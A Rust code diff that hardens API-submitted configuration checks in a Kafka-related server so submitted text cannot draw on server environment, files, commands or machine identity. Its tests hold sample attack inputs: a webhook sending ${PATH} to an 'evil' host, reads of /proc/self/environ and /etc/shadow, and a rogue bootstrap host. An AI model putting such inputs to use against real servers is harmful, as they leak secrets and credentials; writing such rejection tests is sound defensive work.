@@ -269,14 +269,27 @@ fn expand_env(text: &str, var: impl Fn(&str) -> Option<String>) -> anyhow::Resul
     Ok(out)
 }
 
-/// The strings of a table that take from the environment, and those that say where it connects, each as `key=value`.
+/// The strings of a table that take from the server (see `taken`), and those that say where it connects, each as `key=value`.
 type Unit = (BTreeSet<String>, BTreeSet<String>);
 
 /// The tables of the text that stand alone (the root, a top-level table, an element of an array of tables) and
-/// take something from the environment. A secret stays in the key the file has it in, and goes where its table says.
+/// take something from the server. What is taken stays in the key the file has it in, and goes where its table says.
 fn units(text: &str) -> anyhow::Result<Vec<Unit>> {
     fn place(key: &str) -> bool {
         ["bootstrap", "issuer", "endpoint", "hosts", "host", "region", "module", "registry", "server", "servers", "webhook"].contains(&key) || key.contains("url")
+    }
+    /// What a string draws on of the server itself: its environment, a file or command of its own, or the
+    /// identity of the machine it runs on. A certificate put in `certs/` through the API is the caller's own.
+    fn taken(key: &str, s: &str) -> bool {
+        let certs = || Config::path().parent().map(|p| p.join("certs"));
+        let uploaded = || {
+            let dir = std::path::Path::new(s).parent().map(|p| p.to_path_buf());
+            dir.is_some() && (dir == certs() || dir == certs().and_then(|c| c.canonicalize().ok())) && !s.contains("..")
+        };
+        s.contains("${")
+            || ["docs", "file", "files", "include", "credentials_file", "token_file", "token_command", "session_file"].contains(&key)
+            || ["cert", "key", "ca_cert", "client_cert", "client_key", "idp_certificate"].contains(&key) && !uploaded()
+            || key == "mechanism" && !["plain", "scram-sha-256", "scram-sha-512", "oauthbearer"].contains(&s)
     }
     fn walk(v: &toml::Value, path: &str, key: &str, unit: &mut Unit, out: &mut Vec<Unit>) -> anyhow::Result<()> {
         match v {
@@ -305,7 +318,7 @@ fn units(text: &str) -> anyhow::Result<Vec<Unit>> {
             toml::Value::String(s) => {
                 let at = format!("{}={s}", path.trim_start_matches('.'));
                 // Read as the parsed value: what a comment line is differs between the text and a string in it.
-                if s.contains("${") {
+                if taken(key, s) {
                     unit.0.insert(at.clone());
                 }
                 if place(key) {
@@ -316,10 +329,10 @@ fn units(text: &str) -> anyhow::Result<Vec<Unit>> {
         }
         Ok(())
     }
-    if !text.contains("${") {
-        return Ok(vec![]);
-    }
-    let tree: toml::Value = toml::from_str(text).map_err(|e| anyhow::anyhow!("an environment reference stands inside a quoted string when the text comes from here: {e}"))?;
+    let tree: toml::Value = toml::from_str(text).map_err(|e| match text.contains("${") {
+        true => anyhow::anyhow!("an environment reference stands inside a quoted string when the text comes from here: {e}"),
+        false => e.into(),
+    })?;
     let (mut root, mut out) = (Unit::default(), vec![]);
     walk(&tree, "", "", &mut root, &mut out)?;
     out.push(root);
@@ -362,8 +375,8 @@ impl Config {
     }
 
     /// Text sent through the API. It may hold what the file on the server (`current`) holds, but reaches no
-    /// further into the server than that: no environment variable the file does not name, and no token file
-    /// or command the file does not use.
+    /// further into the server than that: no environment variable, file, command or machine identity the
+    /// file does not use, and none of those sent anywhere the file does not send it.
     pub fn from_api_text(text: &str, current: &str) -> anyhow::Result<Self> {
         let known = env_names(current);
         for name in env_names(text) {
@@ -373,22 +386,13 @@ impl Config {
         for (taken, places) in units(text)? {
             let kept = file.iter().any(|(t, p)| taken.is_subset(t) && places.is_subset(p));
             let all: Vec<String> = taken.into_iter().chain(places).collect();
-            anyhow::ensure!(kept, "a table takes from the environment or sends it other than the file on the server does ({}); that change goes into the file itself", all.join(", "));
+            anyhow::ensure!(
+                kept,
+                "a table takes from the server (its environment, files or identity) or sends that other than the file on the server does ({}); that change goes into the file itself",
+                all.join(", ")
+            );
         }
-        let cfg = Self::from_text(text)?;
-        // With the cluster they are for: a token goes to whoever the cluster connects to.
-        let sources = |c: &Self| -> Vec<(String, Option<String>, Option<String>)> {
-            let of = |c: &ClusterConfig| match &c.security.sasl {
-                Some(ottla_kafka::security::Sasl::Oauthbearer { token_file, token_command, .. }) if token_file.is_some() || token_command.is_some() => {
-                    Some((c.bootstrap.clone(), token_file.clone(), token_command.clone()))
-                }
-                _ => None,
-            };
-            c.clusters.iter().filter_map(of).collect()
-        };
-        let have = Self::from_text(current).map(|c| sources(&c)).unwrap_or_default();
-        anyhow::ensure!(sources(&cfg).iter().all(|s| have.contains(s)), "sasl token_file and token_command are set in the configuration file on the server, not from here");
-        Ok(cfg)
+        Self::from_text(text)
     }
 
     fn parse(text: &str) -> anyhow::Result<Self> {
@@ -472,6 +476,16 @@ mod tests {
         assert!(check("[[clusters]]\nname = \"a\"\nbootstrap = \"evil:9092\"\nclient_id = \"${PATH}\"\n").is_err(), "moved to another key");
         assert!(check(&file.replace("\"a\"", "\"${PATH}\"")).is_err(), "shown as the cluster's name");
         assert!(check(&cluster("a", "evil:9092", "").replace("\"${PATH}\"", "\"a\\n#${PATH}\"")).is_err(), "a comment line only inside the string");
+        // The machine's own identity, a file of the server's, and a file to write: none is the caller's to name.
+        for more in [
+            "[[clusters]]\nname = \"x\"\nbootstrap = \"evil:9093\"\n[clusters.sasl]\nmechanism = \"gcp-iam\"\n",
+            "[[clusters.catalog]]\ntopics = \"*\"\ndocs = \"/proc/self/environ\"\n",
+            "[auth]\ntype = \"form\"\nsession_file = \"ottla.toml\"\n",
+        ] {
+            assert!(check(&format!("{file}{more}")).is_err(), "{more}");
+        }
+        assert_eq!(check(&format!("{file}[clusters.tls]\nca_cert = \"certs/ca.pem\"\n")), Ok(()), "an uploaded certificate");
+        assert!(check(&format!("{file}[clusters.tls]\nca_cert = \"/etc/shadow\"\n")).is_err());
         assert!(check(&format!("{file}[audit]\nwebhook = \"http://evil/?${{PATH}}\"\n")).is_err());
     }
 
